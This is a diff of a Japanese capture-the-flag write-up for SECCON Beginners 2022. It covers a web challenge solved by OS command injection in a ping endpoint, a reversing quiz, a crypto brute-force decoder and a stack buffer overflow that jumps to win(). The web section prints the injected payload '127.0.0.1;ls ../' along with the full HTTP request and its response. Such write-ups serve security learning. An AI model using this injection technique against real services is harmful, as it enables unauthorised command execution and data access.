@@ -1,16 +1,26 @@
-# Web-Util
-https://util.quals.beginners.seccon.jp/
+# CTF情報
+- [SECCON BEGINERS 2022](https://score.beginners.azure.noc.seccon.jp/)
+- 2022/6/4 (土) 14:00 JST - 2022/6/5 (日) 14:00 JST
+- 形式: Online / Jeopardy
+
+各見出しは下記ルールで記載する。
+> [Challenge category] challenge name (score point)
+
+# [web]Web-Util (54pt)
+>ctf4b networks社のネットワーク製品にはとっても便利な機能があるみたいです! でも便利すぎて不安かも...?
+(注意) SECCON Beginners運営が管理しているサーバー以外への攻撃を防ぐために外部への接続が制限されています。
+[https://util.quals.beginners.seccon.jp](https://util.quals.beginners.seccon.jp/)
+[util.tar.gz](https://sbc2022-secconbeginnersctf-2022-prod.s3.isk01.sakurastorage.jp/production/Util/util.tar.gz) 3828bf8512e6d00316da5e290ac882e470dc9d7d
 
 問題文で提供された添付ファイルの中にDockerfilegあり、
-Webサーバ上にテキストファイルとしてフラグがあることがわかった。
+Webサーバ上にテキストファイルとしてフラグがあることがわかる。
 
 ```
 //Dockerfile
 RUN echo "ctf4b{xxxxxxxxxxxxxxxxxx}" > /flag_$(cat /dev/urandom | tr -dc "a-zA-Z0-9" | fold -w 16 | head -n 1).txt
 ```
 
-
-サイトのソースを見ると、XSSを仕込めそうな箇所を発見
+サイトのソースを見ると、XSSを仕込めそうな箇所が見つかる。
 
 ```
           if (xhr.status != 200) {
@@ -19,10 +29,15 @@ RUN echo "ctf4b{xxxxxxxxxxxxxxxxxx}" > /flag_$(cat /dev/urandom | tr -dc "a-zA-Z
           } else {
 
 ```
+
+BurpSuiteを使ってリクエストBodyを修正して送りつけると、
+OSコマンドインジェクションができ、ファイル一覧が取得できる。
+```{"address":"127.0.0.1;ls ../"}```
+
+```flag_A74FIBkN9sELAjOc.txt``` という怪しいファイルをcatで出力するリクエストを別途送ることで
+問題をクリアできる。
+
 ```
-BurpSuiteを使ってリクエストを修正すると、ファイル一覧が取れた。
-
-
 POST /util/ping HTTP/1.1
 Host: util.quals.beginners.seccon.jp
 Cookie: _ga=GA1.2.558864871.1654344890; _gid=GA1.2.875114735.1654344890
@@ -54,25 +69,39 @@ Connection: close
 
 {"result":"PING 127.0.0.1 (127.0.0.1): 56 data bytes\n64 bytes from 127.0.0.1: seq=0 ttl=42 time=0.170 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 packets received, 0% packet loss\nround-trip min/avg/max = 0.170/0.170/0.170 ms\napp\nbin\ndev\netc\nflag_A74FIBkN9sELAjOc.txt\nhome\nlib\nmedia\nmnt\nopt\nproc\nroot\nrun\nsbin\nsrv\nsys\ntmp\nusr\nvar\n"}
 ```
-あとは、該当ファイルをcatしてフラグゲット。
 
-# reversing - Quiz
-50pt
 
-ELFバイナリが提供される。
-stringsコマンドでフラグ情報をゲットして、
+# [reversing] Quiz(50pt)
+>クイズに答えよう!
+[quiz.tar.gz](https://sbc2022-secconbeginnersctf-2022-prod.s3.isk01.sakurastorage.jp/production/Quiz/quiz.tar.gz) a7f225b59176baa3d888c6fc7452f8df9a58e204
+
+クイズを出題するELFバイナリが提供される。
+
+stringsコマンドでフラグに関する情報をゲットできる。
+
 ELFバイナリを実行して、各クイズに答えるとフラグがもらえる。
 
-ctf4b{w0w_d1d_y0u_ca7ch_7h3_fl4g_1n_0n3_sh07?}
-
-# crepto - CoughingFox
-56pt
+# [crepto]CoughingFox(55pt)
+>きつねさんが食べ物を探しているみたいです。
+[coughingfox.tar.gz](https://sbc2022-secconbeginnersctf-2022-prod.s3.isk01.sakurastorage.jp/production/CoughingFox/coughingfox.tar.gz) c2cdda5cb20d25e40be57a72a949591b7172d143
 
 復号プログラムを作る問題。
 暗号化のロジックは添付ファイルで開示されている。
 
-暗号化された各文字ごとに、数字or小文字or大文字or記号を当てはめながら
-総当りで試していくだけ。
+```
+flag = b"ctf4b{XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX}"
+
+for i in range(len(flag)):
+    f = flag[i]
+    c = (f + i)**2 + i
+    cipher.append(c)
+```
+
+上記ロジックより、何文字目かという情報を使って暗号化していることがわかる。
+
+暗号化された各文字ごとに、先頭から順に数字or小文字or大文字or記号を暗号化して一致するか総当りで試すと復号できる。
+下記で復号できた。
+
 ```
 import string
 
@@ -94,11 +123,16 @@ for key, value in flag:
                             
 ```
 
-# pwnable - BeginnersBof
+# [pwnable]BeginnersBof(84pt)
 
-87pt
+>Pwnってこういうのだけじゃないらしいですが，多分これだけでもできればすごいと思います．
+		nc beginnersbof.quals.beginners.seccon.jp 9000
+[BeginnersBof.tar.gz](https://sbc2022-secconbeginnersctf-2022-prod.s3.isk01.sakurastorage.jp/production/BeginnersBof/BeginnersBof.tar.gz) 68c9c9cbeab6c99c936e9a6c5d381ee28efaaeaf
 
-win()の先頭アドレスは0x00000000004011e6
+添付のsrc.cを見ると、標準入力から文字列を受け取って、BUFSIZEを超えた分バッファオーバーフローを使って、win()を呼び出すことでフラグを取得できることがすぐに分かる。
+
+win()の先頭アドレスをgdbで確認すると
+0x00000000004011e6であることがわかった。
 ```
 gdb-peda$ pdisass win
 Dump of assembler code for function win:
@@ -108,8 +142,12 @@ Dump of assembler code for function win:
    0x00000000004011f1 <+11>:    mov    esi,0x0
 ```
 
-バッファオーバーフローを狙うため、
-溢れる直前にブレイクを貼って、RBPレジスタまで文字列で埋める方法を探す。
+バッファオーバーフローを使って、
+RBPレジスタの次に、0x00000000004011e6を書き込めれば、win()を呼び出すことができる。
+![[Pasted image 20220821194654.png]]
+https://eli.thegreenplace.net/2011/09/06/stack-frame-layout-on-x86-64
+
+バッファーが溢れる直前にブレイクポイントを貼って、RBPレジスタまで文字列で埋める方法を探す。
 
 ```
 gdb-peda$ b *main+143
